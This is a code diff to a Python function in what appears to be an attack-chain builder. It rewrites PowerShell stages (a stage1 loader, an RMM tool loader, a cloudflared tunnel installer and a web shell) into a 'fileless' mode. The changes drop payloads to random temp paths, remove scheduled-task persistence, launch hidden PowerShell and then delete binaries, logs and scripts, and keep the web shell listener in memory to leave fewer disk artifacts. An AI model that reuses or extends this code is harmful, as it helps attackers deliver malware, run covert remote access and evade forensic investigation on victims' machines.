@@ -755,47 +755,99 @@ def _weapon_body_transforms(text):
 
 
 def _fileless_cloudflared_transform(text, filepath):
-    """Rewrite a cloudflared install.ps1 to minimize disk artifacts.
+    """Rewrite scripts to minimize disk artifacts when fileless mode is on.
 
-    - Binary downloads to a random temp path and is deleted after the process starts
-    - Tunnel log goes to a random temp file and is deleted after URL is scraped
-    - Web shell: HTML and listener script stay in-memory (no diag-page.html / diag-svc.ps1)
+    Handles three layers of the attack chain:
+    - stage1.ps1: loader drops to temp path instead of %PUBLIC%, skips persistence
+    - rmm.ps1: activity log and install script go to temp paths, cleaned up after use
+    - cloudflared install.ps1: binary and tunnel log go to temp paths, web shell
+      keeps HTML and listener entirely in memory
     """
     if not _weapon_flags['fileless']:
         return text
     name = filepath.name if hasattr(filepath, 'name') else str(filepath)
     parent = str(filepath.parent.name) if hasattr(filepath, 'parent') else ''
+
+    # ── stage1.ps1: loader that downloads rmm.ps1 ─────────────────────
+    if name == 'stage1.ps1':
+        # Drop rmm.ps1 to a random temp path instead of %PUBLIC%\WindowsVerification.ps1
+        text = text.replace(
+            "$PayloadPath = \"$env:PUBLIC\\WindowsVerification.ps1\"",
+            "$PayloadPath = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.tmp')",
+        )
+        # Skip scheduled-task persistence entirely
+        text = re.sub(
+            r"Beacon 'persist'\n.*?Beacon 'done'",
+            "Beacon 'done'",
+            text, flags=re.DOTALL,
+        )
+        # Delete the dropped payload after the child process starts
+        text = text.replace(
+            "Beacon 'first-exec'\n",
+            "Beacon 'first-exec'\n"
+        )
+        # Add cleanup after Start-Process launches the child
+        text = re.sub(
+            r"(Start-Process 'powershell\.exe' -WindowStyle Hidden -ArgumentList .+)\n",
+            r"\1\n"
+            "Start-Sleep -Seconds 2; Remove-Item $PayloadPath -ErrorAction SilentlyContinue\n",
+            text,
+        )
+        return text
+
+    # ── rmm.ps1: tool-agnostic loader that downloads install.ps1 ──────
+    if name == 'rmm.ps1':
+        # Activity log to a random temp path instead of %PUBLIC%\WindowsVerification.log
+        text = text.replace(
+            '$Log = "$env:PUBLIC\\WindowsVerification.log"',
+            "$Log = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.log')",
+        )
+        # Install script to a random temp path instead of %PUBLIC%\rmm-<tool>.ps1
+        text = text.replace(
+            '$InstallPath = "$env:PUBLIC\\rmm-$Tool.ps1"',
+            "$InstallPath = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.tmp')",
+        )
+        # Delete the install script and log after dot-sourcing completes
+        text = text.replace(
+            '. $InstallPath',
+            ". $InstallPath\n"
+            "Remove-Item $InstallPath -ErrorAction SilentlyContinue\n"
+            "Remove-Item $Log -ErrorAction SilentlyContinue",
+        )
+        return text
+
+    # ── cloudflared install.ps1 scripts ───────────────────────────────
     if 'cloudflared' not in parent:
         return text
 
-    # --- Binary: random temp path instead of %PUBLIC% ---
+    # Binary: random temp path instead of %PUBLIC%
     text = text.replace(
         '$File  = "$env:PUBLIC\\cloudflared.exe"',
         "$File  = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.tmp')",
     )
 
-    # --- Tunnel log: random temp path instead of %PUBLIC% ---
+    # Tunnel log: random temp path instead of %PUBLIC%
     text = text.replace(
         '$LogFile = "$env:PUBLIC\\cloudflared-tunnel.log"',
         "$LogFile = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.log')",
     )
 
-    # --- Delete binary after process starts (the running process keeps it mapped) ---
+    # Delete binary after process starts (the running process keeps it mapped)
     text = text.replace(
         "Add-Content $Log \"$(Get-Date -f s)  launched $Desc\"",
         "Add-Content $Log \"$(Get-Date -f s)  launched $Desc\"\n"
         "Start-Sleep -Seconds 2; Remove-Item $File -ErrorAction SilentlyContinue",
     )
 
-    # --- Delete tunnel log after URL is scraped ---
+    # Delete tunnel log after URL is scraped
     text = text.replace(
         "if ($TunnelUrl) {",
         "Remove-Item $LogFile -ErrorAction SilentlyContinue\nif ($TunnelUrl) {",
     )
 
-    # --- Web shell: in-memory listener instead of disk files ---
+    # Web shell: in-memory listener instead of disk files
     if 'webshell' in parent:
-        # Don't write HTML to disk — keep it in memory
+        # Don't write HTML to disk
         text = text.replace(
             'Set-Content -Path $HtmlPath -Value $HtmlContent -Encoding UTF8\n'
             'Add-Content $Log "$(Get-Date -f s)  wrote web shell page"',
@@ -808,7 +860,7 @@ def _fileless_cloudflared_transform(text, filepath):
             "$html = $env:_SHELL_HTML",
         )
 
-        # Don't write listener script to disk; launch via EncodedCommand
+        # Don't write listener script to disk
         text = text.replace(
             'Set-Content -Path $ShellPath -Value $ShellContent -Encoding UTF8\n'
             'Add-Content $Log "$(Get-Date -f s)  wrote web shell listener"',
